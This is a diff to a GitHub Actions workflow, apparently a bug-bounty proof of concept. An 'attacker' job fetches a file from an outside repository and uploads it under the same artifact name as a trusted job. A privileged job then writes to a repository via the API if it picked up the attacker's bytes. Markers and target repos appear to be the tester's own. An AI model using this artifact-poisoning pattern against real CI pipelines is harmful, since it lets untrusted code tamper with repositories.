@@ -1,4 +1,4 @@
-name: Owned artifact name race 20261211
+name: Owned artifact name boundary 20261211
 on:
   push:
     paths:
@@ -9,20 +9,36 @@ jobs:
   trusted:
     runs-on: ubuntu-latest
     steps:
-      - run: |
-          printf 'TRUSTED_CONTROL_20261211\n' > payload.txt
-          sleep 10
+      - run: "printf 'TRUSTED_CONTROL_20261211\\n' > payload.txt"
       - uses: actions/upload-artifact@v7
         with:
           name: h1-name-race-${{ github.run_id }}
           path: payload.txt
           overwrite: false
   attacker:
+    needs: trusted
     runs-on: ubuntu-latest
+    permissions:
+      contents: read
     steps:
       - run: |
           curl --fail --silent --show-error --location --max-time 15 'https://raw.githubusercontent.com/broodkiller-1/h1-reusable-host-20261124/main/h1-upload-control-broodkiller-1-20261127.txt' --output payload.txt
-          sleep 10
+      - name: Read-only token write negative
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          python3 - <<'PY'
+          import base64, json, os, urllib.error, urllib.request
+          path = 'probe/' + os.environ['GITHUB_RUN_ID'] + '-artifact-name-negative.txt'
+          url = 'https://api.github.com/repos/broodkiller-2/h1-reusable-host-20261124/contents/' + path
+          body = json.dumps({'message':'Owned read-only negative', 'content':base64.b64encode(b'owned negative marker\n').decode()}).encode()
+          req = urllib.request.Request(url, data=body, method='PUT', headers={'Authorization':'Bearer '+os.environ['GH_TOKEN'], 'Accept':'application/vnd.github+json', 'Content-Type':'application/json', 'User-Agent':'owned-artifact-boundary-test'})
+          try:
+              with urllib.request.urlopen(req, timeout=15) as response: status = response.status
+          except urllib.error.HTTPError as error:
+              status = error.code
+          print('producer_write_status=' + str(status))
+          PY
       - uses: actions/upload-artifact@v7
         with:
           name: h1-name-race-${{ github.run_id }}
@@ -32,10 +48,26 @@ jobs:
     needs: [trusted, attacker]
     if: always()
     runs-on: ubuntu-latest
+    permissions:
+      contents: write
     steps:
       - uses: actions/download-artifact@v8
         with:
           name: h1-name-race-${{ github.run_id }}
           path: observed
-      - run: |
-          if test -f observed/payload.txt; then sha256sum observed/payload.txt; cat observed/payload.txt; else echo 'NO_ARTIFACT'; fi
+      - name: Write protected owned marker only if attacker bytes selected
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          python3 - <<'PY'
+          import base64, json, os, pathlib, urllib.request
+          value = pathlib.Path('observed/payload.txt').read_text()
+          selected = value == 'h1-owned-upload-control-20261127\n'
+          print('selected_attacker=' + str(selected).lower())
+          if selected:
+              path = 'probe/' + os.environ['GITHUB_RUN_ID'] + '-artifact-name-effect.txt'
+              url = 'https://api.github.com/repos/broodkiller-2/h1-reusable-host-20261124/contents/' + path
+              body = json.dumps({'message':'Owned artifact boundary effect', 'content':base64.b64encode(b'OWNED_ARTIFACT_RACE_EFFECT_20261211\n').decode()}).encode()
+              req = urllib.request.Request(url, data=body, method='PUT', headers={'Authorization':'Bearer '+os.environ['GH_TOKEN'], 'Accept':'application/vnd.github+json', 'Content-Type':'application/json', 'User-Agent':'owned-artifact-boundary-test'})
+              with urllib.request.urlopen(req, timeout=15) as response: print('protected_write_status=' + str(response.status))
+          PY
